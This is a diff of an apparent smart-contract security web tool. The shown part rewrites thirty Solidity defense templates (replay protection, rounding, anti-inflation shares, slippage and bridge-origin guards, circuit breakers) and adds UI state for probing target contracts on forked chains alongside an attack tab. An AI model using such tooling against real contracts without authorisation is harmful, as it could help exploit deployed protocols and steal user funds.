+    bytes32 internal constant IMPL_SLOT = 0x360894a13ba1a3210667c828492db98dca3e2076cc3735a920a3ca505d382bbc;
+    uint256[48] private __gap;
+}`
+      },
+      {
+        num: 9,
+        mitigates: 9,
+        title: '_disableInitializers() & One-Time Initializer Guard',
+        summary: 'Locks implementation contract deployment in constructor so initialize() can only run via proxy.',
+        template: (ctx) => `// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+// Defense #09 (Mitigates Exploit #09): Implementation Lock
 
-abstract contract InitializableGuard {
+abstract contract InitializableGuard09 {
     bool private _initialized;
     error AlreadyInitialized();
 
     constructor() {
-        // Lock implementation contract deployment against direct takeover
-        _initialized = true;
+        _initialized = true; // Equivalent to _disableInitializers()
     }
 
     modifier initializer() {
@@ -1466,389 +1757,529 @@ abstract contract InitializableGuard {
 }`
       },
       {
-        num: 9,
-        mitigates: 9,
-        title: 'EIP-712 Typed Data + Strict Nonce & block.chainid',
-        summary: 'Binds signatures to EIP-712 domain separator including block.chainid, verifyingContract, deadline, and incrementing nonces.',
-        template: (ctx) => `// SPDX-License-Identifier: MIT
-pragma solidity ^0.8.24;
-
-// Defense #09: EIP-712 Domain, ChainId & Nonce Enforcement
-// Target Context: ${ctx.targetAddress} (${ctx.chainName})
-
-contract Eip712ReplayProtection {
-    mapping(address => uint256) public nonces;
-    error ExpiredDeadline();
-
-    function domainSeparator(string memory name, string memory version) public view returns (bytes32) {
-        return keccak256(
-            abi.encode(
-                keccak256("EIP712Domain(string name,string version,uint256 chainId,address verifyingContract)"),
-                keccak256(bytes(name)),
-                keccak256(bytes(version)),
-                block.chainid,
-                address(this)
-            )
-        );
-    }
-
-    function consumeNonce(address signer, uint256 deadline) external returns (uint256 currentNonce) {
-        if (block.timestamp > deadline) revert ExpiredDeadline();
-        currentNonce = nonces[signer];
-        nonces[signer] = currentNonce + 1;
-    }
-}`
-      },
-      {
         num: 10,
         mitigates: 10,
-        title: 'permit Deadline + SafeERC20 forceApprove',
-        summary: 'Enforces non-zero deadlines and uses safe allowance updates to avoid approve race conditions and silent failures.',
+        title: 'EIP-712 Domain + Strict Nonce & block.chainid',
+        summary: 'Binds signatures to EIP-712 domain separator (chainId, verifyingContract), deadline, and nonce.',
         template: (ctx) => `// SPDX-License-Identifier: MIT
 pragma solidity ^0.8.24;
+// Defense #10 (Mitigates Exploit #10): EIP-712 Replay Protection
 
-// Defense #10: Safe Allowance & Permit Deadline Validation
-// Target Context: ${ctx.targetAddress} (${ctx.chainName})
+contract Eip712Guard10 {
+    mapping(address => uint256) public nonces;
+    error Expired();
 
-interface IERC20Allowance {
-    function approve(address spender, uint256 amount) external returns (bool);
-}
+    function domainSeparator() public view returns (bytes32) {
+        return keccak256(abi.encode(
+            keccak256("EIP712Domain(string name,string version,uint256 chainId,address verifyingContract)"),
+            keccak256("Protocol"),
+            keccak256("1"),
+            block.chainid,
+            address(this)
+        ));
+    }
 
-library SafeAllowanceLib {
-    error ZeroDeadline();
-    error ApproveFailed();
-
-    function setSafeAllowance(IERC20Allowance token, address spender, uint256 amount, uint256 deadline) internal {
-        if (deadline < block.timestamp) revert ZeroDeadline();
-        if (!token.approve(spender, 0)) revert ApproveFailed();
-        if (!token.approve(spender, amount)) revert ApproveFailed();
+    function useNonce(address signer, uint256 deadline) external returns (uint256 n) {
+        if (block.timestamp > deadline) revert Expired();
+        n = nonces[signer]++;
     }
 }`
       },
       {
         num: 11,
         mitigates: 11,
-        title: 'High-Precision Scaling (1e18) & Rounding Direction Rules',
-        summary: 'Scales intermediate math by 1e18 (mulDiv) and rounds in favor of protocol solvency (down on payouts, up on debt/fees).',
+        title: 'try/catch Permit + SafeERC20 forceApprove',
+        summary: 'Wraps permit() in try/catch checking existing allowance so front-running cannot grief batched calls.',
         template: (ctx) => `// SPDX-License-Identifier: MIT
 pragma solidity ^0.8.24;
+// Defense #11 (Mitigates Exploit #11): Front-Run Safe Permit Wrapper
 
-// Defense #11: High-Precision Scaling & Directional Rounding
-// Target Context: ${ctx.targetAddress} (${ctx.chainName})
+interface IERC20Permit11 {
+    function allowance(address owner, address spender) external view returns (uint256);
+    function permit(address owner, address spender, uint256 value, uint256 deadline, uint8 v, bytes32 r, bytes32 s) external;
+}
 
-library PrecisionMath {
-    uint256 internal constant WAD = 1e18;
-
-    function mulDivDown(uint256 a, uint256 b, uint256 denominator) internal pure returns (uint256) {
-        require(denominator > 0, "Zero denom");
-        return (a * b) / denominator;
-    }
-
-    function mulDivUp(uint256 a, uint256 b, uint256 denominator) internal pure returns (uint256) {
-        require(denominator > 0, "Zero denom");
-        uint256 prod = a * b;
-        if (prod == 0) return 0;
-        return ((prod - 1) / denominator) + 1;
+contract SafePermitWrapper11 {
+    function safePermit(IERC20Permit11 token, address owner, uint256 value, uint256 dl, uint8 v, bytes32 r, bytes32 s) external {
+        try token.permit(owner, address(this), value, dl, v, r, s) {} catch {
+            require(token.allowance(owner, address(this)) >= value, "Permit failed");
+        }
     }
 }`
       },
       {
         num: 12,
         mitigates: 12,
-        title: 'SafeERC20 + Balance-Delta Accounting for Fee-on-Transfer',
-        summary: 'Measures balanceBefore vs balanceAfter on incoming transfers so fee-on-transfer or rebasing tokens never cause over-credit.',
+        title: 'Full-Precision mulDiv & Directional Rounding',
+        summary: 'Performs multiplication before division at 1e18 scale and rounds against the user on protocol actions.',
         template: (ctx) => `// SPDX-License-Identifier: MIT
 pragma solidity ^0.8.24;
+// Defense #12 (Mitigates Exploit #12): Directional Rounding Math
 
-// Defense #12: Balance-Delta Accounting for Fee-on-Transfer Tokens
-// Target Context: ${ctx.targetAddress} (${ctx.chainName})
+library PrecisionMath12 {
+    function mulDivDown(uint256 a, uint256 b, uint256 d) internal pure returns (uint256) {
+        require(d > 0, "Zero denom");
+        return (a * b) / d;
+    }
 
-interface IERC20Delta {
-    function balanceOf(address account) external view returns (uint256);
-    function transferFrom(address from, address to, uint256 amount) external returns (bool);
-}
-
-contract BalanceDeltaAccounting {
-    function pullWithActualDelta(IERC20Delta token, address from, uint256 amount) external returns (uint256 received) {
-        uint256 beforeBal = token.balanceOf(address(this));
-        require(token.transferFrom(from, address(this), amount), "transferFrom failed");
-        uint256 afterBal = token.balanceOf(address(this));
-        received = afterBal - beforeBal;
+    function mulDivUp(uint256 a, uint256 b, uint256 d) internal pure returns (uint256) {
+        require(d > 0, "Zero denom");
+        uint256 p = a * b;
+        return p == 0 ? 0 : ((p - 1) / d) + 1;
     }
 }`
       },
       {
         num: 13,
         mitigates: 13,
-        title: 'Virtual Shares / Dead Shares Anti-Inflation Defense',
-        summary: 'Mints initial dead shares or applies virtual asset/share offsets to neutralize first-depositor share inflation attacks.',
+        title: 'SafeERC20 + Balance-Delta Accounting',
+        summary: 'Measures balanceBefore vs balanceAfter on transferFrom so fee-on-transfer tokens cannot over-credit.',
         template: (ctx) => `// SPDX-License-Identifier: MIT
 pragma solidity ^0.8.24;
+// Defense #13 (Mitigates Exploit #13): Balance-Delta Accounting
 
-// Defense #13: Virtual Shares / Dead Shares Anti-Inflation
-// Target Context: ${ctx.targetAddress} (${ctx.chainName})
+interface IERC20Delta13 {
+    function balanceOf(address) external view returns (uint256);
+    function transferFrom(address, address, uint256) external returns (bool);
+}
 
-contract AntiInflationVaultMath {
-    uint256 public constant VIRTUAL_SHARES = 1e6;
-    uint256 public constant VIRTUAL_ASSETS = 1e6;
-
-    function previewMintShares(uint256 assets, uint256 totalAssets, uint256 totalShares)
-        external
-        pure
-        returns (uint256)
-    {
-        return (assets * (totalShares + VIRTUAL_SHARES)) / (totalAssets + VIRTUAL_ASSETS);
+contract BalanceDeltaVault13 {
+    function pullExactDelta(IERC20Delta13 token, address from, uint256 amount) external returns (uint256 received) {
+        uint256 b0 = token.balanceOf(address(this));
+        require(token.transferFrom(from, address(this), amount), "Transfer failed");
+        received = token.balanceOf(address(this)) - b0;
     }
 }`
       },
       {
         num: 14,
         mitigates: 14,
-        title: 'Commit-Reveal / VRF Randomness Instead of Block Vars',
-        summary: 'Replaces predictable block.timestamp/prevrandao randomness with verifiable randomness (VRF) or two-phase commit-reveal.',
+        title: 'Virtual Shares / Dead Shares Anti-Inflation',
+        summary: 'Applies virtual asset & share offsets (ERC-4626 _decimalsOffset) to block first-depositor inflation.',
         template: (ctx) => `// SPDX-License-Identifier: MIT
 pragma solidity ^0.8.24;
+// Defense #14 (Mitigates Exploit #14): Virtual Shares Anti-Inflation
 
-// Defense #14: Commit-Reveal Pattern for Predictable Inputs
-// Target Context: ${ctx.targetAddress} (${ctx.chainName})
+contract AntiInflationVault14 {
+    uint256 public constant VIRTUAL_SHARES = 1e6;
+    uint256 public constant VIRTUAL_ASSETS = 1e6;
 
-contract CommitRevealGuard {
-    mapping(address => bytes32) public commits;
-    mapping(address => uint256) public commitBlock;
-    error TooEarlyToReveal();
-    error InvalidReveal();
-
-    function commit(bytes32 secretHash) external {
-        commits[msg.sender] = secretHash;
-        commitBlock[msg.sender] = block.number;
-    }
-
-    function reveal(bytes32 secret, uint256 salt) external {
-        if (block.number <= commitBlock[msg.sender]) revert TooEarlyToReveal();
-        if (keccak256(abi.encodePacked(msg.sender, secret, salt)) != commits[msg.sender]) revert InvalidReveal();
-        delete commits[msg.sender];
+    function previewDeposit(uint256 assets, uint256 totalAssets, uint256 totalShares) external pure returns (uint256) {
+        return (assets * (totalShares + VIRTUAL_SHARES)) / (totalAssets + VIRTUAL_ASSETS);
     }
 }`
       },
       {
         num: 15,
         mitigates: 15,
-        title: 'Pagination / Bounded Iterations & Pull-Over-Push Withdrawals',
-        summary: 'Caps batch loop sizes and uses pull-based claims instead of pushing funds to unbounded recipient lists.',
+        title: 'Commit-Reveal / Chainlink VRF Randomness',
+        summary: 'Replaces predictable block.timestamp/prevrandao with multi-block commit-reveal or verifiable VRF.',
         template: (ctx) => `// SPDX-License-Identifier: MIT
 pragma solidity ^0.8.24;
+// Defense #15 (Mitigates Exploit #15): Commit-Reveal Randomness
 
-// Defense #15: Bounded Batch Processing & Pull Claims
-// Target Context: ${ctx.targetAddress} (${ctx.chainName})
+contract CommitReveal15 {
+    mapping(address => bytes32) public commits;
+    mapping(address => uint256) public commitBlock;
 
-contract BoundedPullPattern {
-    uint256 public constant MAX_BATCH_SIZE = 50;
-    mapping(address => uint256) public claimable;
-    error BatchTooLarge();
-
-    function processBatch(address[] calldata users, uint256[] calldata amounts) external {
-        if (users.length > MAX_BATCH_SIZE || users.length != amounts.length) revert BatchTooLarge();
-        for (uint256 i = 0; i < users.length; i++) {
-            claimable[users[i]] += amounts[i];
-        }
+    function commit(bytes32 h) external {
+        commits[msg.sender] = h;
+        commitBlock[msg.sender] = block.number;
     }
 
-    function claim() external {
-        uint256 amt = claimable[msg.sender];
-        claimable[msg.sender] = 0;
-        (bool ok, ) = payable(msg.sender).call{value: amt}("");
-        require(ok, "Claim transfer failed");
+    function reveal(bytes32 secret, uint256 salt) external {
+        require(block.number > commitBlock[msg.sender], "Too early");
+        require(keccak256(abi.encodePacked(msg.sender, secret, salt)) == commits[msg.sender], "Invalid");
+        delete commits[msg.sender];
     }
 }`
       },
       {
         num: 16,
         mitigates: 16,
-        title: 'Strict minAmountOut Slippage & Deadline Enforcement',
-        summary: 'Enforces non-zero minAmountOut bounds and explicit block.timestamp deadlines on all swaps and liquidity operations.',
+        title: 'Bounded Batch Loops & Pull-Over-Push Claims',
+        summary: 'Caps loop batch size and switches payouts to pull-based claim() to prevent gas limit DoS.',
         template: (ctx) => `// SPDX-License-Identifier: MIT
 pragma solidity ^0.8.24;
+// Defense #16 (Mitigates Exploit #16): Bounded Batch + Pull Claim
 
-// Defense #16: Strict Slippage & Deadline Guard
-// Target Context: ${ctx.targetAddress} (${ctx.chainName})
+contract BoundedPull16 {
+    uint256 public constant MAX_BATCH = 50;
+    mapping(address => uint256) public claimable;
 
-contract SlippageDeadlineGuard {
-    error TxExpired();
-    error SlippageExceeded(uint256 got, uint256 minExpected);
+    function creditBatch(address[] calldata users, uint256[] calldata amounts) external {
+        require(users.length <= MAX_BATCH && users.length == amounts.length, "Invalid batch");
+        for (uint256 i = 0; i < users.length; i++) claimable[users[i]] += amounts[i];
+    }
 
-    function enforceSwapBounds(uint256 amountOut, uint256 minAmountOut, uint256 deadline) external view {
-        if (block.timestamp > deadline) revert TxExpired();
-        if (minAmountOut == 0 || amountOut < minAmountOut) {
-            revert SlippageExceeded(amountOut, minAmountOut);
-        }
+    function claim() external {
+        uint256 amt = claimable[msg.sender];
+        claimable[msg.sender] = 0;
+        (bool ok, ) = payable(msg.sender).call{value: amt}("");
+        require(ok, "Claim failed");
     }
 }`
       },
       {
         num: 17,
         mitigates: 17,
-        title: 'Domain-Separated Cross-Chain Origin + Relayer Verification',
-        summary: 'Verifies authorized messaging gateway caller, trusted remote chain ID, and trusted remote sender before executing payloads.',
+        title: 'Strict minAmountOut Slippage & Deadline Guard',
+        summary: 'Requires non-zero minAmountOut and explicit transaction deadline on every swap/rebalance.',
         template: (ctx) => `// SPDX-License-Identifier: MIT
 pragma solidity ^0.8.24;
+// Defense #17 (Mitigates Exploit #17): Slippage & Deadline Enforcement
 
-// Defense #17: Cross-Chain Origin & Endpoint Verification
-// Target Context: ${ctx.targetAddress} (${ctx.chainName})
+contract SlippageGuard17 {
+    error Expired();
+    error Slippage(uint256 got, uint256 minOut);
 
-contract CrossChainOriginGuard {
-    address public immutable trustedGateway;
-    mapping(uint256 => address) public trustedRemoteByChain;
-
-    error UntrustedGateway();
-    error UntrustedRemote();
-
-    constructor(address _gateway) {
-        trustedGateway = _gateway;
-    }
-
-    function setTrustedRemote(uint256 srcChainId, address remoteAddr) external {
-        require(msg.sender == trustedGateway, "Admin only");
-        trustedRemoteByChain[srcChainId] = remoteAddr;
-    }
-
-    function verifyOrigin(uint256 srcChainId, address srcSender) external view {
-        if (msg.sender != trustedGateway) revert UntrustedGateway();
-        if (trustedRemoteByChain[srcChainId] != srcSender || srcSender == address(0)) revert UntrustedRemote();
+    function checkSwap(uint256 amountOut, uint256 minAmountOut, uint256 deadline) external view {
+        if (block.timestamp > deadline) revert Expired();
+        if (minAmountOut == 0 || amountOut < minAmountOut) revert Slippage(amountOut, minAmountOut);
     }
 }`
       },
       {
         num: 18,
         mitigates: 18,
-        title: 'Solvency / Collateralization Invariant Checks',
-        summary: 'Asserts post-action solvency, collateral ratios, and reserve backing before completing borrows, redemptions, or liquidations.',
+        title: 'Trusted Gateway + srcChainId + Remote Sender Guard',
+        summary: 'Verifies msg.sender == trustedGateway AND trustedRemote[srcChainId] == srcSender.',
         template: (ctx) => `// SPDX-License-Identifier: MIT
 pragma solidity ^0.8.24;
+// Defense #18 (Mitigates Exploit #18): Cross-Chain Origin Verification
 
-// Defense #18: Post-Operation Solvency Invariant Check
-// Target Context: ${ctx.targetAddress} (${ctx.chainName})
+contract BridgeOriginGuard18 {
+    address public immutable trustedGateway;
+    mapping(uint256 => address) public trustedRemote;
 
-contract SolvencyInvariantGuard {
-    uint256 public constant MIN_COLLATERAL_BPS = 12500; // 125%
-    uint256 public constant BPS_DENOMINATOR = 10000;
-    error InsolvencyDetected();
+    constructor(address _gw) { trustedGateway = _gw; }
 
-    function assertHealthyPosition(uint256 collateralValue, uint256 debtValue) external pure {
-        if (debtValue == 0) return;
-        if (collateralValue * BPS_DENOMINATOR < debtValue * MIN_COLLATERAL_BPS) {
-            revert InsolvencyDetected();
-        }
+    function verifyOrigin(uint256 srcChainId, address srcSender) external view {
+        require(msg.sender == trustedGateway, "Untrusted gateway");
+        require(srcSender != address(0) && trustedRemote[srcChainId] == srcSender, "Untrusted remote");
     }
 }`
       },
       {
         num: 19,
         mitigates: 19,
-        title: 'Circuit Breakers, Rate Limits & Timelock Governance',
-        summary: 'Adds per-epoch outflow caps, emergency circuit breakers, and timelocked governance changes to contain blast radius.',
+        title: 'Internal Tracked Accounting (Ignore Raw balanceOf)',
+        summary: 'Tracks deposits/reserves in dedicated state variables rather than raw balanceOf(address(this)).',
         template: (ctx) => `// SPDX-License-Identifier: MIT
 pragma solidity ^0.8.24;
+// Defense #19 (Mitigates Exploit #19): Internal Tracked Accounting
 
-// Defense #19: Rate-Limit Circuit Breaker
-// Target Context: ${ctx.targetAddress} (${ctx.chainName})
+contract TrackedAccounting19 {
+    uint256 public totalTrackedAssets;
 
-contract RateLimitCircuitBreaker {
-    uint256 public immutable epochDuration = 1 days;
-    uint256 public immutable maxOutflowPerEpoch;
-    uint256 public currentEpochStart;
-    uint256 public currentEpochOutflow;
-    bool public paused;
-
-    error ProtocolPaused();
-    error OutflowLimitExceeded();
-
-    constructor(uint256 _maxOutflowPerEpoch) {
-        maxOutflowPerEpoch = _maxOutflowPerEpoch;
-        currentEpochStart = block.timestamp;
+    function recordDeposit(uint256 actualDelta) external {
+        totalTrackedAssets += actualDelta;
     }
 
-    function consumeOutflow(uint256 amount) external {
-        if (paused) revert ProtocolPaused();
-        if (block.timestamp >= currentEpochStart + epochDuration) {
-            currentEpochStart = block.timestamp;
-            currentEpochOutflow = 0;
-        }
-        if (currentEpochOutflow + amount > maxOutflowPerEpoch) revert OutflowLimitExceeded();
-        currentEpochOutflow += amount;
+    function recordWithdraw(uint256 amt) external {
+        require(totalTrackedAssets >= amt, "Exceeds tracked");
+        totalTrackedAssets -= amt;
     }
 }`
       },
       {
         num: 20,
         mitigates: 20,
-        title: 'Foundry Invariant & Differential Fuzzing Test Suite',
-        summary: 'Provides a Foundry invariant harness asserting conservation of funds, non-negative solvency, and zero unauthorized state drift.',
+        title: 'Post-Operation Solvency & Health Factor Invariant',
+        summary: 'Asserts collateralRatio >= MIN_COLLATERAL_BPS after every borrow, redeem, or liquidation.',
         template: (ctx) => `// SPDX-License-Identifier: MIT
 pragma solidity ^0.8.24;
+// Defense #20 (Mitigates Exploit #20): Solvency Invariant Check
 
-// Defense #20: Foundry Invariant & Fuzz Test Harness
-// Target Context: ${ctx.targetAddress} (${ctx.chainName})
+contract SolvencyGuard20 {
+    uint256 public constant MIN_COLLATERAL_BPS = 12500;
+    error Insolvent();
 
-interface IInvariantTarget {
-    function totalAssets() external view returns (uint256);
-    function totalDebt() external view returns (uint256);
+    function assertHealthy(uint256 collateralVal, uint256 debtVal) external pure {
+        if (debtVal > 0 && collateralVal * 10000 < debtVal * MIN_COLLATERAL_BPS) revert Insolvent();
+    }
+}`
+      },
+      {
+        num: 21,
+        mitigates: 21,
+        title: 'Strict ERC-2771 isTrustedForwarder & Calldata Length Check',
+        summary: 'Only extracts trailing 20-byte sender when isTrustedForwarder(msg.sender) && msg.data.length >= 20.',
+        template: (ctx) => `// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+// Defense #21 (Mitigates Exploit #21): Hardened ERC2771Context
+
+contract HardenedERC2771_21 {
+    address public immutable trustedForwarder;
+    constructor(address _fwd) { trustedForwarder = _fwd; }
+
+    function _msgSender() internal view returns (address sender) {
+        if (msg.sender == trustedForwarder && msg.data.length >= 20) {
+            assembly { sender := shr(96, calldataload(sub(calldatasize(), 20))) }
+        } else {
+            sender = msg.sender;
+        }
+    }
+}`
+      },
+      {
+        num: 22,
+        mitigates: 22,
+        title: 'ERC20Votes Snapshot Checkpoints + Timelock',
+        summary: 'Reads getPastVotes(voter, proposalSnapshot) from prior blocks so flash-loaned tokens carry 0 votes.',
+        template: (ctx) => `// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+// Defense #22 (Mitigates Exploit #22): Historical Vote Snapshot
+
+interface IVotes22 {
+    function getPastVotes(address account, uint256 timepoint) external view returns (uint256);
 }
 
-contract InvariantSecuritySuite {
-    IInvariantTarget public immutable protocol;
+contract SnapshotGovGuard22 {
+    function votingPower(IVotes22 token, address voter, uint256 snapshotBlock) external view returns (uint256) {
+        require(snapshotBlock < block.number, "Future/current block forbidden");
+        return token.getPastVotes(voter, snapshotBlock);
+    }
+}`
+      },
+      {
+        num: 23,
+        mitigates: 23,
+        title: 'Internal ETH Accounting (Never Strict address(this).balance)',
+        summary: 'Tracks deposited ETH in state variables and uses >= instead of == on balance assertions.',
+        template: (ctx) => `// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+// Defense #23 (Mitigates Exploit #23): Internal ETH Ledger
 
-    constructor(address _protocol) {
-        protocol = IInvariantTarget(_protocol);
+contract SafeEthLedger23 {
+    uint256 public totalEthDeposited;
+
+    function depositEth() external payable {
+        totalEthDeposited += msg.value;
     }
 
-    // Foundry invariant: protocol assets must cover tracked liabilities
-    function invariant_solvencyHold() external view {
-        require(protocol.totalAssets() >= protocol.totalDebt(), "INVARIANT_BREACH_SOLVENCY");
+    function isSolvent() external view returns (bool) {
+        return address(this).balance >= totalEthDeposited; // Never ==
+    }
+}`
+      },
+      {
+        num: 24,
+        mitigates: 24,
+        title: 'Unified 18-Decimal Token Normalization',
+        summary: 'Normalizes all token amounts using IERC20Metadata(token).decimals() to 1e18 before arithmetic.',
+        template: (ctx) => `// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+// Defense #24 (Mitigates Exploit #24): 18-Decimal Normalization
+
+library DecimalNormalizer24 {
+    function to18(uint256 amount, uint8 tokenDecimals) internal pure returns (uint256) {
+        if (tokenDecimals == 18) return amount;
+        if (tokenDecimals < 18) return amount * (10 ** (18 - tokenDecimals));
+        return amount / (10 ** (tokenDecimals - 18));
+    }
+}`
+      },
+      {
+        num: 25,
+        mitigates: 25,
+        title: 'Pre-Action rewardPerToken Accumulator Snapshot',
+        summary: 'Updates global rewardPerTokenStored and userRewardPerTokenPaid BEFORE mutating stake balances.',
+        template: (ctx) => `// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+// Defense #25 (Mitigates Exploit #25): Pre-Stake Accumulator Update
+
+contract StakingAccumulatorGuard25 {
+    uint256 public rewardPerTokenStored;
+    mapping(address => uint256) public userRewardPerTokenPaid;
+    mapping(address => uint256) public rewards;
+
+    modifier updateReward(address account) {
+        // Update rewardPerTokenStored first, then settle user earned before stake/withdraw
+        userRewardPerTokenPaid[account] = rewardPerTokenStored;
+        _;
+    }
+}`
+      },
+      {
+        num: 26,
+        mitigates: 26,
+        title: 'CEI + nonReentrant on ERC-721 / ERC-1155 safeMint',
+        summary: 'Increments minted counts & wallet limits before _safeMint() and guards with nonReentrant.',
+        template: (ctx) => `// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+// Defense #26 (Mitigates Exploit #26): Reentrancy-Safe NFT Mint
+
+contract SafeNftMint26 {
+    uint256 private _lock = 1;
+    uint256 public totalMinted;
+    uint256 public constant MAX_SUPPLY = 10000;
+
+    modifier nonReentrant() {
+        require(_lock == 1, "Reentrant");
+        _lock = 2;
+        _;
+        _lock = 1;
+    }
+
+    function mintSafe() external nonReentrant {
+        require(totalMinted < MAX_SUPPLY, "Sold out");
+        totalMinted++; // Effect BEFORE _safeMint callback
+    }
+}`
+      },
+      {
+        num: 27,
+        mitigates: 27,
+        title: 'Enforce msg.sender Authentication (Ban tx.origin)',
+        summary: 'Replaces all tx.origin authorization checks with msg.sender.',
+        template: (ctx) => `// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+// Defense #27 (Mitigates Exploit #27): msg.sender Only Auth
+
+contract MsgSenderAuth27 {
+    address public owner;
+    error NotOwner();
+
+    constructor() { owner = msg.sender; }
+
+    function privilegedAction() external view {
+        if (msg.sender != owner) revert NotOwner(); // Never use tx.origin
+    }
+}`
+      },
+      {
+        num: 28,
+        mitigates: 28,
+        title: 'OpenZeppelin SafeCast & Checked Bounds',
+        summary: 'Replaces unsafe uint128(x)/uint96(x) casts with SafeCast bounds checks that revert on overflow.',
+        template: (ctx) => `// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+// Defense #28 (Mitigates Exploit #28): SafeCast Bounds Enforcement
+
+library SafeCast28 {
+    error SafeCastOverflow();
+
+    function toUint128(uint256 value) internal pure returns (uint128) {
+        if (value > type(uint128).max) revert SafeCastOverflow();
+        return uint128(value);
+    }
+}`
+      },
+      {
+        num: 29,
+        mitigates: 29,
+        title: 'L2 Sequencer Uptime Feed + Grace Period Guard',
+        summary: 'Queries Chainlink L2 Sequencer Uptime Feed and enforces a 3600s grace window after sequencer recovery.',
+        template: (ctx) => `// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+// Defense #29 (Mitigates Exploit #29): L2 Sequencer Uptime & Grace Period
+
+interface ISeqFeed29 {
+    function latestRoundData() external view returns (uint80, int256, uint256, uint256, uint80);
+}
+
+contract L2SequencerGuard29 {
+    uint256 public constant GRACE_PERIOD = 3600;
+    error SequencerDown();
+    error GracePeriodNotOver();
+
+    function assertSequencerUp(ISeqFeed29 seqFeed) external view {
+        (, int256 answer, uint256 startedAt, , ) = seqFeed.latestRoundData();
+        if (answer != 0) revert SequencerDown();
+        if (block.timestamp - startedAt <= GRACE_PERIOD) revert GracePeriodNotOver();
+    }
+}`
+      },
+      {
+        num: 30,
+        mitigates: 30,
+        title: 'Multisig + Timelock + Epoch Rate-Limit Circuit Breaker',
+        summary: 'Caps per-epoch protocol outflows and routes admin upgrades through a timelock & multisig.',
+        template: (ctx) => `// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+// Defense #30 (Mitigates Exploit #30): Rate-Limit Circuit Breaker
+
+contract CircuitBreaker30 {
+    uint256 public constant EPOCH = 1 days;
+    uint256 public immutable maxOutflowPerEpoch;
+    uint256 public epochStart;
+    uint256 public epochOutflow;
+    bool public paused;
+
+    error Paused();
+    error OutflowCapExceeded();
+
+    constructor(uint256 _cap) {
+        maxOutflowPerEpoch = _cap;
+        epochStart = block.timestamp;
+    }
+
+    function consumeOutflow(uint256 amount) external {
+        if (paused) revert Paused();
+        if (block.timestamp >= epochStart + EPOCH) {
+            epochStart = block.timestamp;
+            epochOutflow = 0;
+        }
+        if (epochOutflow + amount > maxOutflowPerEpoch) revert OutflowCapExceeded();
+        epochOutflow += amount;
     }
 }`
       },
     ];
 
-    // Application state
     const app = {
       parsed: {
-        contractAddress: '0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48',
+        contractAddress: '',
         walletAddress: '',
         chainProfile: CHAIN_PROFILES[0],
-        customRpc: '',
+        customRpc: CHAIN_PROFILES[0].rpc,
+        forkBlock: 'latest',
         explorerUrl: '',
         codeOrNotes: '',
       },
       telemetry: {
         mode: 'IDLE',
-        detail: 'Awaiting swarm run',
-        sourceSummary: 'Public RPC + Sourcify / Fallback',
+        detail: 'Ready to probe',
+        sourceSummary: 'RPC + EIP-1967 + Sourcify',
         blockNumber: null,
         bytecodeLen: null,
         ethBalance: null,
+        proxyImpl: null,
         sourcifyVerified: false,
       },
       agentResults: [],
-      matchedExploitNums: [4, 5, 1, 6],
-      selectedExploitNum: 4,
-      selectedDefenseNum: 4,
+      loopResults: [],
+      loopFilter: 'all',
+      isScanning: false,
+      cancelRequested: false,
+      matchedExploitNums: [],
+      selectedExploitNum: 1,
+      selectedDefenseNum: 1,
       activeTab: 'attack',
-      accuracyScore: 91,
-      recommendedSeverity: 'High',
+      accuracyScore: 0,
+      recommendedSeverity: '--',
       researcherNotes: '',
     };
 
     const dom = {
       singlePasteInput: document.getElementById('singlePasteInput'),
+      forkChainSelect: document.getElementById('forkChainSelect'),
+      forkRpcInput: document.getElementById('forkRpcInput'),
+      forkBlockInput: document.getElementById('forkBlockInput'),
+      scanSpeedSelect: document.getElementById('scanSpeedSelect'),
       parsedMetaPreview: document.getElementById('parsedMetaPreview'),
+      testForkBtn: document.getElementById('testForkBtn'),
+      stopSwarmBtn: document.getElementById('stopSwarmBtn'),
       runSwarmBtn: document.getElementById('runSwarmBtn'),
       sampleLiveBtn: document.getElementById('sampleLiveBtn'),
       sampleOfflineBtn: document.getElementById('sampleOfflineBtn'),
       clearPasteBtn: document.getElementById('clearPasteBtn'),
       telemetryStatusBadge: document.getElementById('telemetryStatusBadge'),
+      hdrExploitProgress: document.getElementById('hdrExploitProgress'),
       hdrAgentProgress: document.getElementById('hdrAgentProgress'),
+      hdrConfirmedCount: document.getElementById('hdrConfirmedCount'),
       hdrAccuracy: document.getElementById('hdrAccuracy'),
-      hdrSeverity: document.getElementById('hdrSeverity'),
       metaTargetAddr: document.getElementById('metaTargetAddr'),
       metaWalletAddr: document.getElementById('metaWalletAddr'),
       metaChainName: document.getElementById('metaChainName'),
@@ -1857,14 +2288,22 @@ contract InvariantSecuritySuite {
       metaSourceInfo: document.getElementById('metaSourceInfo'),
       metaTopVectors: document.getElementById('metaTopVectors'),
       metaRecommendedSeverity: document.getElementById('metaRecommendedSeverity'),
+      pipelineStepLabel: document.getElementById('pipelineStepLabel'),
       pipelinePercentLabel: document.getElementById('pipelinePercentLabel'),
       pipelineProgressBar: document.getElementById('pipelineProgressBar'),
+      countConfirmed: document.getElementById('countConfirmed'),
+      countAdapted: document.getElementById('countAdapted'),
+      countBlocked: document.getElementById('countBlocked'),
+      selfImprovementBanner: document.getElementById('selfImprovementBanner'),
+      selfImproveTableBody: document.getElementById('selfImproveTableBody'),
       agentsGrid: document.getElementById('agentsGrid'),
       tabBtnAttack: document.getElementById('tabBtnAttack'),
       tabBtnDefense: document.getElementById('tabBtnDefense'),
+      tabBtnFoundry: document.getElementById('tabBtnFoundry'),
       tabBtnReport: document.getElementById('tabBtnReport'),
       panelAttack: document.getElementById('panelAttack'),
       panelDefense: document.getElementById('panelDefense'),
+      panelFoundry: document.getElementById('panelFoundry'),
       panelReport: document.getElementById('panelReport'),
       exploitFilterInput: document.getElementById('exploitFilterInput'),
       exploitSelect: document.getElementById('exploitSelect'),
@@ -1886,6 +2325,9 @@ contract InvariantSecuritySuite {
       defenseCodeBlock: document.getElementById('defenseCodeBlock'),
